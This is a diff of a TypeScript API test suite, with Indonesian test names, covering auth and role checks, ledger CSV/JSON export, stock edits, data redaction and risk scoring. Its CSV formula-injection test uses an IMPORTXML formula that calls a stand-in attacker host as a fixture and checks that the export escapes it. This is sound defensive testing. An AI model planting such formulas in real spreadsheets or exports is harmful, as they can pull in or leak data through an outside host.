@@ -7,7 +7,8 @@ import {
   computeEntryHmac,
   verifyLedgerChain,
 } from '../shared/policy-engine/crypto';
-import { getEffectiveTier } from '../shared/policy-engine/router';
+import { getEffectiveTier, formatJakartaIsoDate } from '../shared/policy-engine/router';
+import { computeItemGaieBreakdown } from '../shared/policy-engine/scoring';
 import { dispatchApiRequest } from '../src/api/v1/_router';
 import { resetInMemoryRateLimitsForTest } from '../src/api/v1/_lib/rate-limit';
 import { createIsolatedMemoryStore, getStore } from '../src/api/v1/_lib/store';
@@ -145,7 +146,7 @@ describe('Keamanan Autentikasi & RBAC Server-Side (SEC-01)', () => {
     );
     expect(expRes.status).toBe(200);
     const csv = await expRes.text();
-    expect(csv).toContain('hmacSignature');
+    expect(csv).toContain('hmac_signature');
 
     const ksRes = await dispatchApiRequest(
       new Request('http://localhost/api/v1/system/kill-switch', {
@@ -868,7 +869,7 @@ describe('Sanitasi CSV Formula Injection (SEC-03)', () => {
         attrCode: 'owner',
         eventType: 'blocked',
         action: '=IMPORTXML("http://evil.example","//a")',
-        detailTitle: 'Uji',
+        detailTitle: '=IMPORTXML("http://evil.example","//a")',
         verdict: 'Diblokir',
         verdictTone: 'tier3',
         diff: { removed: '-', added: '-' },
@@ -878,7 +879,212 @@ describe('Sanitasi CSV Formula Injection (SEC-03)', () => {
         hmacSignature: 'def',
       },
     ]);
-    expect(csv).toContain('rowNo,timeWib,attribution');
+    expect(csv).toContain('row_no,timestamp,event_type,actor');
     expect(csv).toContain('"\'=IMPORTXML');
+  });
+});
+
+describe('Sprint 2: Katalog Stok Simulasi, Ekspor Filter WIB, Redaksi & GAIE', () => {
+  async function loginAs(store: ReturnType<typeof createIsolatedMemoryStore>, demoRole: 'Owner' | 'Staf') {
+    const res = await dispatchApiRequest(
+      new Request('http://localhost/api/v1/auth/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ demoRole }),
+      }),
+      store
+    );
+    expect(res.status).toBe(200);
+    return extractSessionCookie(res);
+  }
+
+  it('melindungi GET/PATCH /api/v1/catalog/products dan mencatat perubahan stok ke ledger', async () => {
+    const store = createIsolatedMemoryStore();
+
+    const unauthRes = await dispatchApiRequest(
+      new Request('http://localhost/api/v1/catalog/products'),
+      store
+    );
+    expect(unauthRes.status).toBe(401);
+
+    const stafCookie = await loginAs(store, 'Staf');
+    const listRes = await dispatchApiRequest(
+      new Request('http://localhost/api/v1/catalog/products', {
+        headers: { Cookie: stafCookie },
+      }),
+      store
+    );
+    expect(listRes.status).toBe(200);
+    const listJson = (await listRes.json()) as {
+      ok: boolean;
+      products: Array<{ id: string; stockQty: number; supplierName: string; supplierCode: string }>;
+    };
+    expect(listJson.ok).toBe(true);
+    expect(listJson.products.length).toBeGreaterThan(0);
+    const targetProduct = listJson.products[0]!;
+    expect(targetProduct.supplierName).toBeTruthy();
+    expect(targetProduct.supplierCode).toBeTruthy();
+
+    // Staf wajib ditolak 403 saat mengubah stok
+    const stafPatch = await dispatchApiRequest(
+      new Request(`http://localhost/api/v1/catalog/products/${targetProduct.id}/stock`, {
+        method: 'PATCH',
+        headers: { 'Content-Type': 'application/json', Cookie: stafCookie },
+        body: JSON.stringify({ stockQty: 6 }),
+      }),
+      store
+    );
+    expect(stafPatch.status).toBe(403);
+
+    const ownerCookie = await loginAs(store, 'Owner');
+    for (const invalidQty of [-1, 10001, 4.5, 'enam']) {
+      const badRes = await dispatchApiRequest(
+        new Request(`http://localhost/api/v1/catalog/products/${targetProduct.id}/stock`, {
+          method: 'PATCH',
+          headers: { 'Content-Type': 'application/json', Cookie: ownerCookie },
+          body: JSON.stringify({ stockQty: invalidQty }),
+        }),
+        store
+      );
+      expect(badRes.status).toBe(400);
+    }
+
+    const okRes = await dispatchApiRequest(
+      new Request(`http://localhost/api/v1/catalog/products/${targetProduct.id}/stock`, {
+        method: 'PATCH',
+        headers: { 'Content-Type': 'application/json', Cookie: ownerCookie },
+        body: JSON.stringify({ stockQty: 6 }),
+      }),
+      store
+    );
+    expect(okRes.status).toBe(200);
+    const okJson = (await okRes.json()) as {
+      ok: boolean;
+      product: { id: string; stockQty: number };
+      ledgerRowNo: number;
+    };
+    expect(okJson.product.stockQty).toBe(6);
+    expect(okJson.ledgerRowNo).toBeGreaterThan(0);
+
+    const afterList = await dispatchApiRequest(
+      new Request('http://localhost/api/v1/catalog/products', {
+        headers: { Cookie: ownerCookie },
+      }),
+      store
+    );
+    const afterJson = (await afterList.json()) as {
+      products: Array<{ id: string; stockQty: number }>;
+    };
+    expect(afterJson.products.find((p) => p.id === targetProduct.id)?.stockQty).toBe(6);
+
+    const ledgerRes = await dispatchApiRequest(
+      new Request('http://localhost/api/v1/ledger?q=Stok%20simulasi', {
+        headers: { Cookie: ownerCookie },
+      }),
+      store
+    );
+    expect(ledgerRes.status).toBe(200);
+    const ledgerJson = (await ledgerRes.json()) as {
+      entries: Array<{ action: string; detailTitle: string }>;
+    };
+    expect(
+      ledgerJson.entries.some((e) => e.action.includes('STOCK_SIMULATION_UPDATED'))
+    ).toBe(true);
+  });
+
+  it('mengekspor CSV ledger 15 kolom lengkap sesuai filter query & WIB serta menjaga sanitasi', async () => {
+    const store = createIsolatedMemoryStore();
+    const ownerCookie = await loginAs(store, 'Owner');
+
+    // Tambahkan entri unik agar filter q & event dapat diuji akurat
+    const productsRes = await dispatchApiRequest(
+      new Request('http://localhost/api/v1/catalog/products', {
+        headers: { Cookie: ownerCookie },
+      }),
+      store
+    );
+    const productsJson = (await productsRes.json()) as { products: Array<{ id: string }> };
+    await dispatchApiRequest(
+      new Request(`http://localhost/api/v1/catalog/products/${productsJson.products[0]!.id}/stock`, {
+        method: 'PATCH',
+        headers: { 'Content-Type': 'application/json', Cookie: ownerCookie },
+        body: JSON.stringify({ stockQty: 6 }),
+      }),
+      store
+    );
+
+    const todayWib = formatJakartaIsoDate(new Date().toISOString());
+    const csvRes = await dispatchApiRequest(
+      new Request(
+        `http://localhost/api/v1/ledger/export?format=csv&attr=owner&fromDate=${todayWib}&toDate=${todayWib}&q=stok`,
+        { headers: { Cookie: ownerCookie } }
+      ),
+      store
+    );
+    expect(csvRes.status).toBe(200);
+    const csvText = await csvRes.text();
+    const lines = csvText.trim().split('\n');
+    expect(lines[0]).toBe(
+      'row_no,timestamp,event_type,actor,detail_title,rule_version_id,tier,decision,reason,amount_idr,model_id,prompt_version,prev_hash,entry_hash,hmac_signature'
+    );
+    expect(lines.length).toBeGreaterThanOrEqual(2);
+
+    const jsonRes = await dispatchApiRequest(
+      new Request(
+        `http://localhost/api/v1/ledger/export?format=json&attr=owner&fromDate=${todayWib}&toDate=${todayWib}&q=stok`,
+        { headers: { Cookie: ownerCookie } }
+      ),
+      store
+    );
+    expect(jsonRes.status).toBe(200);
+    const jsonPayload = (await jsonRes.json()) as {
+      exported_entry_count: number;
+      total_entries_in_chain: number;
+      applied_filters: { attr: string; q: string };
+    };
+    expect(jsonPayload.exported_entry_count).toBeGreaterThanOrEqual(1);
+    expect(jsonPayload.total_entries_in_chain).toBeGreaterThanOrEqual(jsonPayload.exported_entry_count);
+    expect(jsonPayload.applied_filters.attr).toBe('owner');
+    expect(jsonPayload.applied_filters.q).toBe('stok');
+  });
+
+  it('menyimpan redactedAt setelah redaksi UU PDP dan menghitung 4 dimensi GAIE dengan benar', async () => {
+    const store = createIsolatedMemoryStore();
+    const ownerCookie = await loginAs(store, 'Owner');
+
+    const redactRes = await dispatchApiRequest(
+      new Request('http://localhost/api/v1/customers/%23PLG-4410/redact', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Cookie: ownerCookie },
+        body: JSON.stringify({}),
+      }),
+      store
+    );
+    expect(redactRes.status).toBe(200);
+    const redactJson = (await redactRes.json()) as { redactedAtIso: string };
+
+    const consentsRes = await dispatchApiRequest(
+      new Request('http://localhost/api/v1/consents', {
+        headers: { Cookie: ownerCookie },
+      }),
+      store
+    );
+    const consentsJson = (await consentsRes.json()) as {
+      items: Array<{ id: string; redactedAt?: string | null }>;
+    };
+    const row = consentsJson.items.find((c) => c.id === '#PLG-4410');
+    expect(row?.redactedAt).toBe(redactJson.redactedAtIso);
+
+    const inbox = await store.getInboxItems();
+    const poItem = inbox.find((i) => i.kind === 'po')!;
+    const gaie = computeItemGaieBreakdown(poItem, 3_000_000, { previewQty: 90 });
+    expect(gaie.dimensions.map((d) => d.key)).toEqual([
+      'regulatory',
+      'proximity',
+      'reversibility',
+      'sensitivity',
+    ]);
+    expect(gaie.totalScore).toBeGreaterThan(0);
+    expect(gaie.maxScore).toBe(12);
   });
 });
